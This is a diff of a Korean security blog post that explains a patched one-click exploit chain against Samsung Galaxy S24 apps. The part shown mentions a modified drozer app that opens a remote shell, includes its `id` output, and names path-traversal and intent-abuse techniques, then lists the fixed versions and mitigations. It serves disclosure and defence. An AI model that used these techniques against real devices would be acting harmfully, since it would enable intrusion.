+이렇게 설치된 앱은 모바일 보안 점검 도구인 [drozer](https://github.com/ReversecLabs/drozer)를 고친 것으로, 실행되면 외부에서 접속할 수 있는 셸을 연다. 공격자가 셸에 접속해 `id`를 실행한 결과는 다음과 같다.
+
+```text
+uid=10356(u0_a356) gid=10356(u0_a356) ...
+context=u:r:untrusted_app_32:s0:c100,c257,c512,c768
+```
+
+그렇다면 이제 휴대폰 전체가 공격자의 것이 된 걸까?  
+`untrusted_app`은 일반 앱에 기본으로 붙는 [SELinux 타입](https://source.android.com/docs/security/features/selinux/concepts?hl=ko)이다. 즉, 공격자가 얻은 것은 일반 앱 하나의 권한이고 샌드박스는 그대로이므로, 카카오톡 대화 같은 다른 앱의 데이터를 바로 읽을 수는 없다.
+
+공격할 수 있는 상황도 제한적이다. 공격자의 휴대폰이 피해자의 블루투스 범위 안에 있어야 하고, 그 휴대폰에서 만든 QR 코드의 값도 서버에 미리 넣어 두어야 한다.  
+이처럼 아무에게나 통하는 공격은 아니지만, 가까이 있는 사람을 노린다면 충분히 심각하다고 생각한다. 링크를 한 번 누른 것만으로 설치를 허용하고 버튼을 누르는 과정이 모두 생략되고, 공격자가 고른 앱이 실행되기 때문이다.
 
 ---
 
 ## 대응 방안
 
-지금까지 살펴본 복합적인 익스플로잇 체인은 안드로이드 OS 커널의 제로데이(0-Day)나 메모리 오염과 같은 고도화된 취약점이 아닌, 각 애플리케이션 개발 단계에서의 검증 누락과 논리적 결함에서 기인했다.  
-삼성은 2024년 12월 보안 업데이트를 통해 해당 취약점들을 패치했으나, 근본적인 방어를 위해서는 안드로이드 생태계 전반에 걸쳐 다음과 같은 아키텍처 관점의 보안이 요구된다.
+삼성은 CVE-2024-49413을 2024년 12월 [보안 업데이트](https://security.samsungmobile.com/securityUpdate.smsb?year=2024&month=12)로 수정했고, 나머지 넷은 각 앱의 업데이트로 수정했다. 따라서 사용자는 시스템과 앱을 모두 업데이트해야 한다.
 
-### Intent Schema 및 URL 로드 검증 강화
+| 취약점 | 앱 | 심각도 | 수정된 버전 |
+| --- | --- | --- | --- |
+| CVE-2024-49418 | Gaming Hub | Moderate | 6.1.03.4 (한국), 7.1.02.4 (글로벌) |
+| CVE-2024-49419 | Gaming Hub | Moderate | 6.1.03.4 (한국), 7.1.02.4 (글로벌) |
+| CVE-2024-49420 | Gaming Hub | Moderate | 6.1.04.6 (한국), 7.1.03.7 (글로벌) |
+| CVE-2024-49421 | Quick Share Agent | Moderate | 3.5.14.47 (Android 12), 3.5.19.41 (Android 13), 3.5.19.42 (Android 14) |
+| CVE-2024-49413 | Smart Switch Agent | High | 2024년 12월 보안 업데이트 |
 
-WebView는 외부 입력을 직접적으로 처리하는 관문이므로 매우 철저한 검증이 수반되어야 한다.
+### 웹페이지가 열 수 있는 화면 제한하기
 
-첫째, 허용된 도메인을 검증할 때는 단순히 `startsWith()`와 같이 문자열의 시작 부분만 검사해서는 안 되며, 정규표현식이나 URL 파싱 모듈을 통해 도메인의 끝(TLD)과 경로가 정확히 일치하는지 확인해야 한다.
+주소를 검사할 때는 문자열의 앞부분이 아닌 도메인 전체를 비교하고, 검사를 통과하지 못한 페이지는 열지 않아야 한다.
 
-둘째, 웹 서버가 `302 Redirect` 응답을 통해 `intent://` 스킴을 반환할 때 이를 무비판적으로 `Intent.parseUri()`에 넘겨 실행해서는 안 된다.
-WebView 내에서 Intent 스킴을 처리할 때는 외부에서 임의의 Component 나 브라우저 외부의 앱을 강제로 실행하지 못하도록 사전에 정의된 안전한 액티비티만 호출 가능하게끔 화이트리스트 기반의 검증 로직을 구현해야 한다.
+WebView에서 `intent://` 주소를 처리할 때도 열 수 있는 화면을 제한해야 한다.  
+예를 들어 Chrome은 `BROWSABLE`로 선언된 화면만 열고, 사용자가 직접 누르지 않은 `intent://` 주소는 [실행하지 않는다](https://developer.chrome.com/docs/android/intents). 타이머로 화면을 차례로 여는 이번 공격은 Chrome이었다면 통하지 않았을 가능성이 높다.
 
-### 외부 데이터 경로 검증 및 패키지 서명 확인
+### 다른 기기나 앱에서 받은 값 확인하기
 
-앱 간 통신(IPC)이나 클라이언트가 전달하는 데이터는 언제든 변조될 수 있다는 Zero Trust관점을 가져야 한다.
+파일을 저장할 때는 `../`까지 해석한 최종 경로가 정해진 폴더 안에 있는지 확인해야 한다. `IsPrivateShare`처럼 보내는 쪽이 정하는 값에 따라 검사를 건너뛰어서도 안 된다.
 
-퀵 쉐어의 사례처럼 `IsPrivateShare`와 같은 특정 플래그 값이 True라고 해서 데이터의 무결성을 맹신하고 경로 조작 문자(`../`) 필터링을 건너뛰는 예외 처리를 두어서는 안 된다.  
-모든 외부 입력 파일 경로는 예외 없이 엄격하게 검증되어야 한다.
-
-또한, 스마트 스위치 에이전트와 같이 파일 설치와 같은 민감한 권한을 수행하는 앱은, 다운로드된 파일의 출처가 기기 내부(Content Provider 등)라 할지라도 설치 직전에 해당 APK 파일이 신뢰할 수 있는 개발자(예: 삼성)에 의해 정상적으로 서명되었는지 반드시 검증해야 한다.
+사용자 대신 앱을 설치하는 기능이라면, 파일을 어디서 받았든 설치하기 전에 서명을 확인해야 한다.
 
 ---
 
 ## 마치며
 
-본 글에서 분석한 삼성 갤럭시 S24의 1-Click 익스플로잇 체인은 안드로이드의 강력한 샌드박스 보안 모델이 적용되어 있더라도, 서로 다른 앱들의 사소한 실수 몇 가지가 어떻게 전체 시스템의 붕괴로 이어질 수 있는지를 여실히 보여준다.
+다섯 취약점 중 하나만으로 링크 한 번에 앱을 설치할 수 있는 것은 없었다.  
+주소 검사를 통과해도 웹페이지가 열릴 뿐이고, 다른 앱의 화면을 열 수 있어도 설치할 파일이 없었으며, 파일을 보내더라도 Smart Switch Agent가 받아 올 수 있는 폴더에 넣어야 했다. 이렇게 하나씩 부족한 부분을 다른 취약점이 채워 주면서 앱 설치까지 이어졌다.
 
-공격자는 게이밍 허브의 URL 검증 누락을 시작으로, 퀵 쉐어의 자동 다운로드라는 정상적인 기능을 악용했으며, 경로 조작을 통해 파일을 숨기고, GPUWatch의 노출된 Content Provider를 브릿지 삼아, 최종적으로 서명 검증이 없는 스마트 스위치를 통해 악성 앱을 무단 설치해 냈다.
+그래도 남는 빈 곳은 취약점으로 분류되지 않은 기능이 채웠다. QR 코드로 파일을 받는 기능과, 다른 앱에 파일을 넘겨주는 기능이다.  
+하나씩 보면 어느 앱에나 있을 수 있겠다 싶은 것들인데, 이를 연결해 앱 설치까지 이어 간 체이닝 자체가 흥미로웠다.
 
-이 모든 과정이 사용자의 링크 클릭 단 한 번만으로, 어떠한 경고창도 없이 백그라운드에서 조용히 일어났다.
-
-결국 안전한 모바일 환경을 구축한다는 것은, 각 앱이 가진 권한을 최소화하는 동시에 다른 앱이나 서버로부터 넘겨받은 데이터와 파라미터들이 정말로 인가된 정상 로직을 거친 것인지를 끊임없이 의심하고 검증하는 과정일 것이다.
-
-이 글이 모바일 샌드박스 환경을 개발하는 엔지니어들과, 보이지 않는 정상 기능들 사이의 연결 고리를 찾아 공격 벡터를 엮어내는 보안 연구자들에게 직관적인 인사이트를 제공하는 단서가 되기를 바란다.
+삼성이 매긴 심각도는 취약점 하나하나에 대한 것이어서, 이렇게 이어졌을 때의 결과까지는 드러나지 않는다.  
+심각도가 낮아 뒤로 미뤄 둔 취약점이라도, 같은 휴대폰에 있는 다른 앱과 연결되면 어떤 결과로 이어질 수 있는지 함께 살펴볼 필요가 있다고 생각한다.
 
 ---
 
-> 참고자료
+> 참고자료  
 > https://www.nccgroup.com/media/vodcuxpw/samsung-galaxy-s24-whitepaper.pdf  
-> https://www.shielder.com/blog/2024/04/element-android-cve-2024-26131-cve-2024-26132-never-take-intents-from-strangers/  
-> https://developer.android.com/privacy-and-security/risks/insecure-webview-native-bridges?hl=ko
+> https://www.zerodayinitiative.com/blog/2024/10/23/pwn2own-ireland-2024-day-two-results  
+> https://security.samsungmobile.com/serviceWeb.smsb?year=2024&month=12  
+> https://security.samsungmobile.com/securityUpdate.smsb?year=2024&month=12  
+> https://developer.chrome.com/docs/android/intents  
+> https://developer.android.com/guide/components/intents-filters?hl=ko  
+> https://developer.android.com/privacy-and-security/risks/android-exported?hl=ko  
+> https://developer.android.com/guide/topics/providers/content-providers?hl=ko  
+> https://source.android.com/docs/security/app-sandbox?hl=ko  
